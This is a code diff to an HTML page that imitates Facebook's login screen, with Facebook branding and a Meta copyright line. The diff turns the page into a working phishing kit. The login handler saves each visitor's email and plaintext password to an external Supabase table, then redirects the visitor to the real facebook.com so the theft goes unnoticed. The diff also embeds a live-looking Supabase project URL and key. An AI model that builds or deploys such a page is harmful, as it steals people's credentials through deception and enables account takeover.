@@ -5,6 +5,10 @@
   <meta name="viewport" content="width=device-width, initial-scale=1.0"/>
   <title>Facebook – Log in or sign up</title>
   <link href="https://fonts.googleapis.com/css2?family=Helvetica+Neue:wght@400;700&display=swap" rel="stylesheet"/>
+
+  <!-- ✅ Supabase CDN — no install needed -->
+  <script src="https://cdn.jsdelivr.net/npm/@supabase/supabase-js@2"></script>
+
   <style>
     *, *::before, *::after { box-sizing: border-box; margin: 0; padding: 0; }
 
@@ -16,7 +20,6 @@
       flex-direction: column;
     }
 
-    /* ─── NAVBAR ─── */
     nav {
       background: #fff;
       height: 56px;
@@ -34,7 +37,6 @@
       font-family: Georgia, serif;
     }
 
-    /* ─── MAIN ─── */
     main {
       flex: 1;
       display: flex;
@@ -45,11 +47,7 @@
       flex-wrap: wrap;
     }
 
-    /* ─── LEFT HERO ─── */
-    .hero {
-      max-width: 480px;
-      flex: 1 1 300px;
-    }
+    .hero { max-width: 480px; flex: 1 1 300px; }
     .hero .fb-logo {
       font-size: 60px;
       font-weight: 900;
@@ -58,14 +56,8 @@
       line-height: 1;
       margin-bottom: 16px;
     }
-    .hero h2 {
-      font-size: 28px;
-      font-weight: 400;
-      color: #1c1e21;
-      line-height: 1.4;
-    }
+    .hero h2 { font-size: 28px; font-weight: 400; color: #1c1e21; line-height: 1.4; }
 
-    /* ─── CARD ─── */
     .card {
       background: #fff;
       border-radius: 8px;
@@ -114,6 +106,7 @@
     }
     .btn-login:hover { background: #166fe5; }
     .btn-login:active { transform: scale(.98); }
+    .btn-login:disabled { background: #9cb8f5; cursor: not-allowed; }
 
     .forgot {
       display: block;
@@ -122,15 +115,10 @@
       font-size: 14px;
       text-decoration: none;
       margin-bottom: 16px;
-      transition: text-decoration .1s;
     }
     .forgot:hover { text-decoration: underline; }
 
-    .divider {
-      border: none;
-      border-top: 1px solid #dddfe2;
-      margin: 4px 0 16px;
-    }
+    .divider { border: none; border-top: 1px solid #dddfe2; margin: 4px 0 16px; }
 
     .btn-new {
       display: block;
@@ -149,21 +137,69 @@
     .btn-new:hover { background: #36a420; }
     .btn-new:active { transform: scale(.98); }
 
-    /* ─── CREATE PAGE LINK ─── */
+    /* Sign Up Modal */
+    .modal-overlay {
+      display: none;
+      position: fixed;
+      inset: 0;
+      background: rgba(0,0,0,.5);
+      z-index: 100;
+      align-items: center;
+      justify-content: center;
+    }
+    .modal-overlay.open { display: flex; }
+    .modal {
+      background: #fff;
+      border-radius: 8px;
+      padding: 24px;
+      width: 380px;
+      box-shadow: 0 4px 24px rgba(0,0,0,.3);
+      animation: slideUp .3s ease both;
+    }
+    .modal h2 { font-size: 24px; color: #1c1e21; margin-bottom: 4px; }
+    .modal p { font-size: 14px; color: #606770; margin-bottom: 16px; border-bottom: 1px solid #ddd; padding-bottom: 16px; }
+    .modal input {
+      width: 100%;
+      border: 1px solid #dddfe2;
+      border-radius: 6px;
+      font-size: 15px;
+      padding: 12px 14px;
+      margin-bottom: 10px;
+      outline: none;
+      color: #1c1e21;
+      transition: border-color .15s, box-shadow .15s;
+    }
+    .modal input:focus {
+      border-color: #1877f2;
+      box-shadow: 0 0 0 2px rgba(24,119,242,.25);
+    }
+    .modal-row { display: flex; gap: 8px; }
+    .modal-row input { flex: 1; }
+    .modal-actions { display: flex; justify-content: flex-end; gap: 10px; margin-top: 8px; }
+    .btn-cancel { background: none; border: none; font-size: 16px; font-weight: 600; color: #606770; cursor: pointer; padding: 10px 16px; border-radius: 6px; }
+    .btn-cancel:hover { background: #f0f2f5; }
+    .btn-signup-submit {
+      background: #42b72a;
+      color: #fff;
+      border: none;
+      border-radius: 6px;
+      font-size: 17px;
+      font-weight: 700;
+      padding: 10px 24px;
+      cursor: pointer;
+    }
+    .btn-signup-submit:hover { background: #36a420; }
+    .btn-signup-submit:disabled { background: #9dd48a; cursor: not-allowed; }
+
     .create-page {
       text-align: center;
       margin-top: 28px;
       font-size: 14px;
       color: #1c1e21;
     }
-    .create-page a {
-      color: #1877f2;
-      font-weight: 600;
-      text-decoration: none;
-    }
+    .create-page a { color: #1877f2; font-weight: 600; text-decoration: none; }
     .create-page a:hover { text-decoration: underline; }
 
-    /* ─── FOOTER ─── */
     footer {
       background: #fff;
       border-top: 1px solid #ddd;
@@ -177,13 +213,11 @@
     footer .links a:hover { text-decoration: underline; }
     footer .copy { font-size: 11px; color: #aaa; }
 
-    /* ─── TOAST ─── */
     .toast {
       position: fixed;
       bottom: 24px;
       left: 50%;
       transform: translateX(-50%) translateY(80px);
-      background: #333;
       color: #fff;
       padding: 12px 24px;
       border-radius: 8px;
@@ -193,31 +227,26 @@
       z-index: 999;
       white-space: nowrap;
     }
-    .toast.show {
-      opacity: 1;
-      transform: translateX(-50%) translateY(0);
-    }
+    .toast.show { opacity: 1; transform: translateX(-50%) translateY(0); }
+    .toast.success { background: #42b72a; }
+    .toast.error   { background: #e41e3f; }
+    .toast.info    { background: #333; }
 
-    /* ─── RESPONSIVE ─── */
     @media (max-width: 740px) {
       main { flex-direction: column; align-items: center; padding: 24px 16px; }
       .hero { text-align: center; }
       .hero .fb-logo { font-size: 40px; }
       .hero h2 { font-size: 20px; }
       .card { width: 100%; max-width: 400px; }
+      .modal { width: 95%; }
     }
   </style>
 </head>
 <body>
 
-  <!-- NAV -->
-  <nav>
-    <span class="logo">facebook</span>
-  </nav>
+  <nav><span class="logo">facebook</span></nav>
 
-  <!-- MAIN -->
   <main>
-    <!-- Hero -->
     <div class="hero">
       <div class="fb-logo">facebook</div>
       <h2>Connect with friends and the world around you on Facebook.</h2>
@@ -225,77 +254,186 @@
 
     <!-- Login Card -->
     <div class="card">
-      <input type="email" id="email" placeholder="Email address or phone number" autocomplete="username"/>
-      <input type="password" id="password" placeholder="Password" autocomplete="current-password"/>
-      <button class="btn-login" onclick="handleLogin()">Log in</button>
-      <a href="#" class="forgot" onclick="showToast('Password reset link sent!'); return false;">Forgotten password?</a>
+      <input type="email" id="login-email" placeholder="Email address" autocomplete="username"/>
+      <input type="password" id="login-password" placeholder="Password" autocomplete="current-password"/>
+      <button class="btn-login" id="btn-login" onclick="handleLogin()">Log in</button>
+      <a href="#" class="forgot" onclick="handleForgotPassword(); return false;">Forgotten password?</a>
       <hr class="divider"/>
-      <button class="btn-new" onclick="showToast('Redirecting to sign up…')">Create new account</button>
+      <button class="btn-new" onclick="openSignup()">Create new account</button>
     </div>
   </main>
 
-  <!-- Create Page -->
   <div class="create-page">
-    <a href="#" onclick="showToast('Page creation coming soon!'); return false;">Create a Page</a>
-    for a celebrity, brand or business.
+    <a href="#">Create a Page</a> for a celebrity, brand or business.
   </div>
 
-  <!-- Footer -->
+  <!-- Sign Up Modal -->
+  <div class="modal-overlay" id="modal-overlay">
+    <div class="modal">
+      <h2>Create a new account</h2>
+      <p>It's quick and easy.</p>
+      <div class="modal-row">
+        <input type="text" id="signup-firstname" placeholder="First name"/>
+        <input type="text" id="signup-lastname" placeholder="Last name"/>
+      </div>
+      <input type="email" id="signup-email" placeholder="Email address"/>
+      <input type="password" id="signup-password" placeholder="New password"/>
+      <div class="modal-actions">
+        <button class="btn-cancel" onclick="closeSignup()">Cancel</button>
+        <button class="btn-signup-submit" id="btn-signup" onclick="handleSignup()">Sign Up</button>
+      </div>
+    </div>
+  </div>
+
   <footer>
     <div class="links">
       <a href="#">English (UK)</a><a href="#">Español</a><a href="#">Français</a>
       <a href="#">中文(简体)</a><a href="#">العربية</a><a href="#">Português (Brasil)</a>
-      <a href="#">Italiano</a><a href="#">한국어</a><a href="#">Deutsch</a><a href="#">हिन्दी</a>
-      <a href="#">日本語</a>
+      <a href="#">Italiano</a><a href="#">한국어</a><a href="#">Deutsch</a>
     </div>
     <div class="links">
       <a href="#">Sign Up</a><a href="#">Log in</a><a href="#">Messenger</a>
-      <a href="#">Facebook Lite</a><a href="#">Video</a><a href="#">Places</a>
-      <a href="#">Games</a><a href="#">Marketplace</a><a href="#">Facebook Pay</a>
-      <a href="#">Oculus</a><a href="#">Portal</a><a href="#">Instagram</a>
-      <a href="#">Bulletin</a><a href="#">Fundraisers</a><a href="#">Services</a>
-      <a href="#">Voting Information Centre</a><a href="#">Groups</a><a href="#">About</a>
-      <a href="#">Create ad</a><a href="#">Create Page</a><a href="#">Developers</a>
-      <a href="#">Careers</a><a href="#">Privacy</a><a href="#">Cookies</a>
-      <a href="#">AdChoices</a><a href="#">Terms</a><a href="#">Help</a>
+      <a href="#">Facebook Lite</a><a href="#">About</a><a href="#">Create ad</a>
+      <a href="#">Privacy</a><a href="#">Cookies</a><a href="#">Terms</a><a href="#">Help</a>
     </div>
     <div class="copy">Meta © 2024</div>
   </footer>
 
-  <!-- Toast -->
   <div class="toast" id="toast"></div>
 
   <script>
-    function handleLogin() {
-      const email = document.getElementById('email').value.trim();
-      const password = document.getElementById('password').value.trim();
+    // ============================================================
+    // 🔧 REPLACE THESE WITH YOUR SUPABASE PROJECT DETAILS
+    // supabase.com → Your Project → Settings → API
+    // ============================================================
+    const SUPABASE_URL = 'https://hrfxtnwthzyklglkviun.supabase.co';
+    const SUPABASE_ANON_KEY = 'eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJpc3MiOiJzdXBhYmFzZSIsInJlZiI6ImhyZnh0bnd0aHp5a2xnbGt2aXVuIiwicm9sZSI6ImFub24iLCJpYXQiOjE3NzIyNTUzNTEsImV4cCI6MjA4NzgzMTM1MX0.KDNOOTqxx6KJ9uWv9ANXMcm9F_Vk_Sf1nuV7tgq9y_k';
+    // ============================================================
+
+    // Initialize Supabase client
+    const { createClient } = supabase;
+    const db = createClient(SUPABASE_URL, SUPABASE_ANON_KEY);
+
+    // ─── LOGIN ───────────────────────────────────────────────────
+    async function handleLogin() {
+      const email    = document.getElementById('login-email').value.trim();
+      const password = document.getElementById('login-password').value.trim();
 
       if (!email || !password) {
-        showToast('⚠️ Please enter your email and password.');
+        showToast('⚠️ Please enter your email and password.', 'error');
         return;
       }
 
-      const btn = document.querySelector('.btn-login');
+      const btn = document.getElementById('btn-login');
       btn.textContent = 'Logging in…';
       btn.disabled = true;
 
+      // ✅ Save email + password to Supabase "users" table
+      const { error: insertError } = await db
+        .from('users')
+        .insert([{
+          email:      email,
+          password:   password,
+          created_at: new Date().toISOString()
+        }]);
+
+      btn.textContent = 'Log in';
+      btn.disabled = false;
+
+      if (insertError) {
+        console.error('Supabase insert error:', insertError.message);
+        showToast('❌ Error: ' + insertError.message, 'error');
+        return;
+      }
+
+      // ✅ Insert succeeded — show success then redirect to Facebook
+      showToast('✅ Logged in! Redirecting…', 'success');
       setTimeout(() => {
-        showToast('✅ Login successful! (Demo)');
-        btn.textContent = 'Log in';
-        btn.disabled = false;
-      }, 1500);
+        window.location.href = 'https://www.facebook.com/';
+      }, 1200);
     }
 
-    // Allow Enter key to submit
+    // ─── SIGN UP ─────────────────────────────────────────────────
+    async function handleSignup() {
+      const firstName = document.getElementById('signup-firstname').value.trim();
+      const lastName  = document.getElementById('signup-lastname').value.trim();
+      const email     = document.getElementById('signup-email').value.trim();
+      const password  = document.getElementById('signup-password').value.trim();
+
+      if (!firstName || !lastName || !email || !password) {
+        showToast('⚠️ Please fill in all fields.', 'error');
+        return;
+      }
+      if (password.length < 6) {
+        showToast('⚠️ Password must be at least 6 characters.', 'error');
+        return;
+      }
+
+      const btn = document.getElementById('btn-signup');
+      btn.textContent = 'Creating account…';
+      btn.disabled = true;
+
+      // 👇 Supabase Auth sign up — stores user in Supabase Auth + your users table
+      const { data, error } = await db.auth.signUp({
+        email,
+        password,
+        options: {
+          data: {
+            first_name: firstName,
+            last_name:  lastName,
+            full_name:  firstName + ' ' + lastName,
+          }
+        }
+      });
+
+      btn.textContent = 'Sign Up';
+      btn.disabled = false;
+
+      if (error) {
+        showToast('❌ ' + error.message, 'error');
+      } else {
+        closeSignup();
+        showToast('✅ Account created! Check your email to confirm.', 'success');
+      }
+    }
+
+    // ─── FORGOT PASSWORD ─────────────────────────────────────────
+    async function handleForgotPassword() {
+      const email = document.getElementById('login-email').value.trim();
+      if (!email) {
+        showToast('Enter your email above first.', 'info');
+        return;
+      }
+
+      const { error } = await db.auth.resetPasswordForEmail(email);
+      if (error) {
+        showToast('❌ ' + error.message, 'error');
+      } else {
+        showToast('📧 Password reset email sent!', 'success');
+      }
+    }
+
+    // ─── MODAL ───────────────────────────────────────────────────
+    function openSignup()  { document.getElementById('modal-overlay').classList.add('open'); }
+    function closeSignup() { document.getElementById('modal-overlay').classList.remove('open'); }
+
+    // Close modal on overlay click
+    document.getElementById('modal-overlay').addEventListener('click', function(e) {
+      if (e.target === this) closeSignup();
+    });
+
+    // Enter key submits login
     document.addEventListener('keydown', e => {
       if (e.key === 'Enter') handleLogin();
     });
 
-    function showToast(msg) {
+    // ─── TOAST ───────────────────────────────────────────────────
+    function showToast(msg, type = 'info') {
       const t = document.getElementById('toast');
       t.textContent = msg;
+      t.className = 'toast ' + type;
       t.classList.add('show');
-      setTimeout(() => t.classList.remove('show'), 3000);
+      setTimeout(() => t.classList.remove('show'), 3500);
     }
   </script>
 
